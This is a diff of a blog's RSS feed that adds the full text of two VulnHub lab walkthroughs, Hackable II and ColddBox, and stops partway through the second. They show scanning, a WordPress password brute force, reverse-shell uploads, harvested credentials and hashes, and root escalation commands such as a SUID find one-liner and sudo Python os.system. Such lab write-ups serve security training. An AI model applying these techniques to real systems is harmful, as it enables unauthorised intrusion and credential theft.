@@ -1,166 +1,435 @@
 <?xml version="1.0" encoding="utf-8" standalone="yes"?>
-<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom">
+<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom" xmlns:content="http://purl.org/rss/1.0/modules/content/">
   <channel>
     <title>VulnHub Walkthroughs  on Null Blog</title>
     <link>https://nvru.github.io/walkthrough/vulnhub/</link>
     <description>Recent content in VulnHub Walkthroughs  on Null Blog</description>
-    <generator>Hugo -- gohugo.io</generator>
-    <language>en-US</language>
-    <lastBuildDate>Mon, 27 Jul 2026 00:00:00 +0000</lastBuildDate><atom:link href="https://nvru.github.io/walkthrough/vulnhub/index.xml" rel="self" type="application/rss+xml" />
+    <generator>Hugo</generator>
+    <language>en</language>
+    <lastBuildDate>Mon, 27 Jul 2026 00:00:00 +0000</lastBuildDate>
+    <atom:link href="https://nvru.github.io/walkthrough/vulnhub/index.xml" rel="self" type="application/rss+xml" />
     <item>
       <title>Hackable II - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/vulnhub/hackable2/</link>
       <pubDate>Mon, 27 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/vulnhub/hackable2/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.80.46.142&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.80.46.210&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, abuse anonymous FTP file uploads to gain initial access through a web-accessible upload directory, and escalate privileges by abusing a misconfigured &lt;code&gt;sudo&lt;/code&gt; rule allowing Python execution as root.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/vulnhub/hackable2/vm.png&#34; alt=&#34;Machine information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.80.46.210 -- -A -oA nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Open 10.80.46.210:21
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Open 10.80.46.210:22
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Open 10.80.46.210:80
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;A full Nmap scan was then performed.&lt;/p&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;nmap -sSCV -A -oN nmap/ports 10.80.46.210 -p21,22,80
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT   STATE SERVICE VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;21/tcp open  ftp     ProFTPD
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| ftp-anon: Anonymous FTP login allowed
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_-rw-r--r--   1 0 0 109 Nov 26 2020 CALL.html
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp open  ssh     OpenSSH 7.2p2 Ubuntu
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp open  http    Apache 2.4.18 (Ubuntu)
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Only three services were exposed, making them the primary focus for enumeration.&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Hackable II VulnHub machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.80.46.142</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.80.46.210</code></li>
+</ul>
+<p>The objective was to enumerate the target, abuse anonymous FTP file uploads to gain initial access through a web-accessible upload directory, and escalate privileges by abusing a misconfigured <code>sudo</code> rule allowing Python execution as root.</p>
+<p><img alt="Machine information" loading="lazy" src="/images/vulnhub/hackable2/vm.png"></p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="rustscan">RustScan</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.80.46.210 -- -A -oA nmap/rust
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Open 10.80.46.210:21
+</span></span><span style="display:flex;"><span>Open 10.80.46.210:22
+</span></span><span style="display:flex;"><span>Open 10.80.46.210:80
+</span></span></code></pre></div><p>A full Nmap scan was then performed.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nmap -sSCV -A -oN nmap/ports 10.80.46.210 -p21,22,80
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT   STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>21/tcp open  ftp     ProFTPD
+</span></span><span style="display:flex;"><span>| ftp-anon: Anonymous FTP login allowed
+</span></span><span style="display:flex;"><span>|_-rw-r--r--   1 0 0 109 Nov 26 2020 CALL.html
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>22/tcp open  ssh     OpenSSH 7.2p2 Ubuntu
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>80/tcp open  http    Apache 2.4.18 (Ubuntu)
+</span></span></code></pre></div><p>Only three services were exposed, making them the primary focus for enumeration.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="ftp">FTP</h3>
+<p>Anonymous FTP authentication was enabled.</p>
+<p><img alt="FTP Login" loading="lazy" src="/images/vulnhub/hackable2/ftp.png"></p>
+<p>Only a single file named <code>CALL.html</code> was present.</p>
+<p>Inspecting the file did not immediately reveal anything useful.</p>
+<p><img alt="CALL.html" loading="lazy" src="/images/vulnhub/hackable2/cat_ftp.png"></p>
+<p>While testing the FTP service, it was discovered that anonymous users could also upload files.</p>
+<p>At this point, I suspected the uploaded files might be served by the web server.</p>
+<hr>
+<h3 id="http">HTTP</h3>
+<p>Browsing to port <strong>80</strong> showed the default Apache page.</p>
+<p>Viewing the page source revealed a hidden hint encouraging directory brute forcing.</p>
+<p><img alt="HTTP Source" loading="lazy" src="/images/vulnhub/hackable2/http_src.png"></p>
+<hr>
+<h3 id="directory-enumeration">Directory Enumeration</h3>
+<p>To locate hidden directories, I used Feroxbuster.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>feroxbuster <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-u http://10.80.46.210 <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-w ~/wordlists/seclists/Discovery/Web-Content/DirBuster-2007_directory-list-2.3-big.txt <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-x txt,html,js,php,png,jpg,jpeg,xml,sql
+</span></span></code></pre></div><p>The scan quickly identified a directory exposing uploaded FTP files.</p>
+<p><img alt="Directory Enumeration" loading="lazy" src="/images/vulnhub/hackable2/dir_brute.png"></p>
+<p>The previously uploaded test file (<code>CALL1.html</code>) was accessible through the browser, confirming that files uploaded via FTP were served directly by Apache.</p>
+<p><img alt="FTP WEB" loading="lazy" src="/images/vulnhub/hackable2/it_worked.png"></p>
+<p>This provided an ideal path for uploading a web shell.</p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>A reverse shell payload was uploaded through FTP and executed from the discovered web directory.</p>
+<p>The payload connected back successfully, resulting in a shell as:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>www-data
+</span></span></code></pre></div><p><img alt="Reverse Shell Upload" loading="lazy" src="/images/vulnhub/hackable2/upload_revshell.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="www-data--shrek">www-data → shrek</h3>
+<p>During local enumeration, I discovered a hidden file named:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>.runme.sh
+</span></span></code></pre></div><p><img alt="Found .runme.sh" loading="lazy" src="/images/vulnhub/hackable2/fnd_runme.png"></p>
+<p>Reading the file revealed what appeared to be credentials:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>cf4c2232354952690368f1b3dfdfb24d:onion
+</span></span></code></pre></div><p><img alt="Contents of .runme.sh" loading="lazy" src="/images/vulnhub/hackable2/cat_runme.png"></p>
+<p>Using these credentials allowed me to switch to the <code>shrek</code> user.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>shrek:onion
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>su shrek
+</span></span></code></pre></div><p><img alt="Switch to shrek" loading="lazy" src="/images/vulnhub/hackable2/brute_su_shrek.png"></p>
+<hr>
+<h3 id="shrek--root">shrek → root</h3>
+<p>The first step was checking sudo permissions.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p>The output showed that <code>shrek</code> could execute <strong>Python 3.5</strong> as root without supplying a password.</p>
+<p>This is dangerous because Python can execute arbitrary operating system commands through the <code>os</code> module.</p>
+<p>The following commands were sufficient to obtain a root shell.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#f92672">import</span> os
+</span></span><span style="display:flex;"><span>os<span style="color:#f92672">.</span>system(<span style="color:#e6db74">&#34;/bin/bash&#34;</span>)
+</span></span></code></pre></div><p>Executing the payload resulted in a root shell.</p>
+<p><img alt="Root Shell" loading="lazy" src="/images/vulnhub/hackable2/su_root.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>shrek:onion
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<p>The root flag was successfully retrieved.</p>
+<p><img alt="Root Flag" loading="lazy" src="/images/vulnhub/hackable2/root_flag.png"></p>
+]]></content:encoded>
     </item>
-    
     <item>
       <title>ColddBox - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/vulnhub/colddbox/</link>
       <pubDate>Mon, 20 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/vulnhub/colddbox/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.245.58.142&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.245.58.242&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, gain initial access by compromising a vulnerable WordPress installation, and escalate privileges by abusing a misconfigured SUID binary.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/vulnhub/colddbox/ss.png&#34; alt=&#34;Machine information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;enumeration&#34;&gt;Enumeration&lt;/h2&gt;
-&lt;h3 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h3&gt;
-&lt;h4 id=&#34;rustscan&#34;&gt;RustScan&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.245.58.242
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Output:&lt;/p&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Open 10.245.58.242:80
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Open 10.245.58.242:4512
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h4 id=&#34;nmap&#34;&gt;Nmap&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;sudo nmap -sSCV -A -p80,4512 -oN nmap/ports 10.245.58.242
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Results:&lt;/p&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT     STATE SERVICE VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp   open  http    Apache httpd 2.4.18 (Ubuntu)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;4512/tcp open  ssh     OpenSSH 7.2p2 Ubuntu 4ubuntu2.10
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;HTTP Title: ColddBox | One more machine
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;WordPress 4.1.31
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Only two TCP ports were exposed: HTTP on port &lt;strong&gt;80&lt;/strong&gt; and SSH on port &lt;strong&gt;4512&lt;/strong&gt;.&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the ColddBox: Easy machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.245.58.142</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.245.58.242</code></li>
+</ul>
+<p>The objective was to enumerate the target, gain initial access by compromising a vulnerable WordPress installation, and escalate privileges by abusing a misconfigured SUID binary.</p>
+<p><img alt="Machine information" loading="lazy" src="/images/vulnhub/colddbox/ss.png"></p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="port-scanning">Port Scanning</h3>
+<h4 id="rustscan">RustScan</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.245.58.242
+</span></span></code></pre></div><p>Output:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Open 10.245.58.242:80
+</span></span><span style="display:flex;"><span>Open 10.245.58.242:4512
+</span></span></code></pre></div><h4 id="nmap">Nmap</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo nmap -sSCV -A -p80,4512 -oN nmap/ports 10.245.58.242
+</span></span></code></pre></div><p>Results:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT     STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>80/tcp   open  http    Apache httpd 2.4.18 (Ubuntu)
+</span></span><span style="display:flex;"><span>4512/tcp open  ssh     OpenSSH 7.2p2 Ubuntu 4ubuntu2.10
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>HTTP Title: ColddBox | One more machine
+</span></span><span style="display:flex;"><span>WordPress 4.1.31
+</span></span></code></pre></div><p>Only two TCP ports were exposed: HTTP on port <strong>80</strong> and SSH on port <strong>4512</strong>.</p>
+<hr>
+<h3 id="wordpress-enumeration">WordPress Enumeration</h3>
+<p>Browsing to the website revealed a standard WordPress installation with nothing immediately interesting.</p>
+<p>After performing directory brute forcing, I discovered a hidden directory:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>hidden/
+</span></span></code></pre></div><p>Visiting the directory displayed a short message containing three names that looked like potential usernames:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>C0ldd
+</span></span><span style="display:flex;"><span>Philib
+</span></span><span style="display:flex;"><span>Hugo
+</span></span></code></pre></div><p>These names appeared to be useful for further WordPress enumeration, so I proceeded to verify whether they were valid users.</p>
+<p><img alt="Hidden Directory" loading="lazy" src="/images/vulnhub/colddbox/hidden.png"></p>
+<hr>
+<h3 id="user-enumeration">User Enumeration</h3>
+<p>Using WPScan, valid usernames were identified.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>philip
+</span></span><span style="display:flex;"><span>C0ldd
+</span></span></code></pre></div><p>The administrator account (<strong>C0ldd</strong>) was then targeted with a password brute-force attack.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>wpscan --url http://10.245.58.242 <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-P ~/wordlists/rockyou.txt <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-U creds/users
+</span></span></code></pre></div><p>Successful credentials:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>C0ldd : 9876543210
+</span></span><span style="display:flex;"><span>C0ldd : iluvrich
+</span></span></code></pre></div><p>The password <strong>9876543210</strong> successfully authenticated to the WordPress admin panel.</p>
+<p><img alt="WordPress Admin" loading="lazy" src="/images/vulnhub/colddbox/log_wp_admin.png"></p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>After logging into the WordPress dashboard as <strong>C0ldd</strong>, I uploaded the PentestMonkey PHP reverse shell by modifying a theme file.</p>
+<p><img alt="Uploading Reverse Shell" loading="lazy" src="/images/vulnhub/colddbox/put_rev_shell.png"></p>
+<p>Triggering the modified page executed the payload and provided a shell as <strong>www-data</strong>.</p>
+<p><img alt="Reverse Shell" loading="lazy" src="/images/vulnhub/colddbox/rev_www_data.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="enumerating-wordpress">Enumerating WordPress</h3>
+<p>The first file inspected was the WordPress configuration.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cat wp-config.php
+</span></span></code></pre></div><p>Database credentials were recovered.</p>
+<p><img alt="Database Credentials" loading="lazy" src="/images/vulnhub/colddbox/mysql_config.png"></p>
+<p>Since MySQL was running locally, I connected using the recovered credentials and extracted the WordPress user hashes.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>c0ldd:$P$BJs9aAEh2WaBXC2zFhhoBrDUmN1g0i1
+</span></span><span style="display:flex;"><span>hugo:$P$B2512D1ABvEkkcFZ5lLilbqYFT1plC/
+</span></span><span style="display:flex;"><span>philip:$P$BXZ9bXCbA1JQuaCqOuuIiY4vyzjK/Y.
+</span></span></code></pre></div><p>After cracking the hashes with John the Ripper:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>c0ldd : 9876543210
+</span></span><span style="display:flex;"><span>hugo  : password123456
+</span></span></code></pre></div><p>Although additional credentials were recovered, they did not lead to privilege escalation.</p>
+<p><img alt="Recovered Hashes" loading="lazy" src="/images/vulnhub/colddbox/hashes.png"></p>
+<hr>
+<h3 id="abusing-a-suid-binary">Abusing a SUID Binary</h3>
+<p>Continuing local enumeration, I searched for SUID binaries.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>find / -type f -perm -4000 -ls 2&gt;/dev/null
+</span></span></code></pre></div><p>Among the results was an unusual entry:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/usr/bin/find
+</span></span></code></pre></div><p>The <code>find</code> binary had the SUID bit set.</p>
+<p>According to GTFOBins, <code>find</code> can be abused to execute commands with elevated privileges when it has the SUID permission.</p>
+<p>Running:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>/usr/bin/find . -exec /bin/sh -p <span style="color:#ae81ff">\;</span> -quit
+</span></span></code></pre></div><p>spawned a root shell.</p>
+<p><img alt="Root Shell" loading="lazy" src="/images/vulnhub/colddbox/root.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>WordPress
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>C0ldd:9876543210
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Recovered
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>hugo:password123456
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<h3 id="user">User</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>RmVsaWNpZGFkZXMsIHByaW1lciBuaXZlbCBjb25zZWd1aWRvIQ==
+</span></span></code></pre></div><p>Decoded:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Felicidades, primer nivel conseguido!
+</span></span></code></pre></div><h3 id="root">Root</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>wqFGZWxpY2lkYWRlcywgbcOhcXVpbmEgY29tcGxldGFkYSE=
+</span></span></code></pre></div><p>Decoded:</p>
